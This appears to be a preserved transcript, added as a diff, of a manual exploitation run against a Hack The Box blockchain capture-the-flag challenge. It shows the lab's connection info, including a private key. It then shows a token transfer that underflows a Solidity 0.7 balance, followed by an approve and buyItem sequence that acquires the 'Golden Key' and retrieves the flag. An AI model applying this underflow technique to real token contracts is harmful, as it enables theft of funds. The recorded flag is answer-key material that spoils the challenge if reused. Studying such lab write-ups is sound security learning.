@@ -1,0 +1,63 @@
+HTB Blockchain Challenge - "Token to Wonderland" (Wonderland)
+Manual exploitation run #1 - preserved transcript
+====================================================================
+
+Target endpoint: http://154.57.164.77:35325
+RPC:             http://154.57.164.77:35325/rpc
+chainId:         0x7a69 (31337)
+
+GET /connection_info (instance 1):
+{
+  "PrivateKey": "0x0d6f1c5de1a48fa426a9ce672917994aabeb88cfc3fe9ccd30258cc260118c78",
+  "Address": "0x15460B4cCB92d91eFA9ad7E3A980F5d50ca3e503",
+  "TargetAddress": "0x2A82790616a8C4B3D414036C67D85B7Ce5167a60",
+  "setupAddress": "0xEA76F575856A92A342aD115e575364231798ed6F"
+}
+
+Setup.TARGET()                  -> 0x2A82790616a8C4B3D414036C67D85B7Ce5167a60
+Setup.isSolved(player) initial  -> false
+Player ETH balance              -> 5000000000000000000000 (5000 ETH)
+Setup ETH balance               -> 1000000000000000000 (1 ETH)
+
+Shop storage slot 0 (items)     -> 0x...0003 (3 items)
+Shop storage slot 1 (silverCoin)-> 0xafb6b8a605c9cb569083a6d7f445fef24e0fe707
+  -> SilverCoin address: 0xafb6b8a605c9cb569083a6d7f445fef24e0fe707
+
+SilverCoin.name()               -> "SilverCoins"
+SilverCoin.symbol()             -> "SVC"
+SilverCoin.decimals()           -> 18
+SilverCoin.totalSupply()        -> 1000000000000000 (1e15)
+balanceOf(player) initial       -> 100
+Shop.viewItem(2) initial        -> "Golden Key", 25000000, 0x2A82790616a8C4B3D414036C67D85B7Ce5167a60
+
+--------------------------------------------------------------------
+Transaction 1: SilverCoin.transfer(Shop, 1000) from a balance of 100
+  tx hash: 0x8be6ba7c4a7880adb0cd9666c6aaa44dce0a5961f97ff8b292a33b6838f04efe
+  status:  0x1 (success)
+  Effect:  _balances[player] = 100 - 1000 underflows in Solidity 0.7
+           = 2^256 - 900
+           = 115792089237316195423570985008687907853269984665640564039457584007913129639036
+  balanceOf(player) after -> 115792089237316195423570985008687907853269984665640564039457584007913129639036
+  Shop receives 1000 SVC.
+
+Transaction 2: SilverCoin.approve(Shop, 25000000)
+  tx hash: 0x663247f8526e57e2bfa3575c3ca375ae98115b6b41bf295fbd48c309f503e920
+  status:  0x1 (success)
+  Effect:  allowance[player][Shop] = 25,000,000 SVC
+
+Transaction 3: Shop.buyItem(2)   // index 2 = "Golden Key", price 25,000,000
+  tx hash: 0xe22efa1da451271cfc623e0ced7407121a7fc5c6b490a095f15d4ae0f14feaf2
+  status:  0x1 (success)
+  Effect:  Shop calls silverCoin.transferFrom(player, Shop, 25000000).
+           - _spendAllowance: 25,000,000 >= 25,000,000 -> OK, allowance 0
+           - _transferFrom: fromBalance (2^256-900) >= 25,000,000 -> OK
+           - items[2].owner = player
+
+Shop.viewItem(2) after          -> "Golden Key", 25000000, 0x15460B4cCB92d91eFA9ad7E3A980F5d50ca3e503
+Setup.isSolved(player) after    -> true
+
+GET /flag
+  HTTP 200
+  HTB{und32f10w_70_937_7h3_k3y}
+
+(The /flag endpoint restarts the chain; the next instance rotates all addresses.)
